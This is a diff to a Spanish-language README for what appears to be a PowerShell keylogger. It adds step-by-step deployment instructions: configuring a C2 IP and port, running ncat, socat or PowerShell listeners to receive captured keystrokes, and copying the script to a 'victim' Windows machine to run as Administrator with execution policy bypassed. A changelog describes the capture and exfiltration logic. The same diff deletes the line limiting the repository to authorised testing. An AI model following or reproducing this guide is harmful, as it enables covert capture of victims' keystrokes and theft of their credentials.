@@ -124,4 +124,87 @@ Algunos indicadores que pueden ayudar a identificar comportamientos sospechosos 
 
 ---
 
-*Repositorio destinado al aprendizaje, investigación en ciberseguridad, CTF y pruebas autorizadas.*
+## 🚀 Instalación y Uso
+
+Paso 1: Configurar el servidor C2
+
+Edita las primeras líneas del script:
+
+C2_IP     = "IP"   # IP de tu servidor (Kali/Pwnbox)
+$C2_PUERTO = PUERTO # Puerto de escucha
+
+Paso 2: Iniciar el Listener (Servidor C2)
+
+Debes abrir un puerto a la escucha para recibir los datos. Tienes varias opciones dependiendo de tu sistema:
+Opción A: En Linux (Kali, Pwnbox, etc.) usando ncat
+
+ncat -lvnp TU_PUERTO_AQUI --keep
+
+Nota: Usa --keep para que el listener no se cierre después de la primera conexión).
+Opción B: En Linux usando socat (Recomendado por estabilidad)
+
+socat TCP-LISTEN:TU_PUERTO_AQUI,reuseaddr,fork -
+
+Opción C: En Windows (PowerShell)
+
+Abre una consola de PowerShell como Administrador y ejecuta el siguiente bloque (recuerda cambiar el puerto):
+
+$puerto = TU_PUERTO_AQUI
+$listener = [System.Net.Sockets.TcpListener]::$puerto
+$listener.Start()
+Write-Host "Escuchando en el puerto $puerto... (Ctrl+C para salir)"
+
+try {
+    while ($true) {
+        if (-not $listener.Pending()) {
+            Start-Sleep -Milliseconds 200
+            continue
+        }
+        $client = $listener.AcceptTcpClient()
+        Write-Host "`n[+] Conexion desde $($client.Client.RemoteEndPoint)"
+        $stream = $client.GetStream()
+        $reader = New-Object System.IO.StreamReader($stream)
+        try { while (($line = $reader.ReadLine()) -ne $null) { Write-Host $line } } catch {}
+        Write-Host "[-] Cliente desconectado, esperando otra conexion..."
+        $client.Close()
+    }
+}
+finally {
+    $listener.Stop()
+    Write-Host "`nListener detenido, puerto liberado."
+}
+
+Paso 3: Ejecutar en la Víctima
+
+    Copia el archivo del script en la máquina Windows víctima (Escritorio, carpeta TEMP, etc.).
+
+    Abre PowerShell como Administrador (Haz clic derecho -> Ejecutar como Administrador).
+
+    Ejecuta el script evadiendo las políticas de ejecución:
+
+powershell -NoProfile -ExecutionPolicy Bypass -File "C:\Ruta\key_mo.ps1"
+
+💡 Modo Debug: Si quieres ver si hay errores, puedes forzar al script a ejecutarse en primer plano (sin ocultarse) añadiendo -f $true al final:
+powershell -NoProfile -ExecutionPolicy Bypass -File "C:\Ruta\he5.ps1" -f $true
+
+📝 Changelog / Historial de Correcciones
+
+    v1.0: Versión inicial (fallaba al capturar letras, repetía teclas).
+
+    v1.1: Corrección del mapeo de letras y uso de -band 0x8000.
+
+    v1.2: Añadido edge detection para eliminar repeticiones.
+
+    v1.3: El buffer se limpia solo si el envío fue exitoso; intervalo aumentado para reducir ruido.
+
+    v1.4 (Actual):
+
+        Añadido soporte completo para el Numpad.
+
+        Intervalo ajustado a 10-12 segundos.
+
+        Mínimo de 5 caracteres para enviar (optimización de tráfico).
+
+        Corrección de errores de codificación con caracteres especiales.
+
+        Código refactorizado y simplificado.
